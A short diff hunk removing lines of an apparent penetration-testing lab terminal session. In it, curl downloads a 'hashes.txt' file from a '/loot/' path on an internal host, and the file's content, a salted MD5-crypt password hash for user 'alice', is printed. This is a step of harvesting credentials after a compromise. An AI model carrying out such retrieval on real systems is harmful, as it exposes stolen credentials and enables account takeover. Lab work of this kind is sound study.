@@ -1,6 +1,0 @@
-└─$ curl -fsS http://10.30.50.10/loot/hashes.txt -o /tmp/hashes.txt
-cat /tmp/hashes.txt
-
-alice:$1$labsalt$ps72mlRU5/6MyuCh2GwC/0
-
-[0]
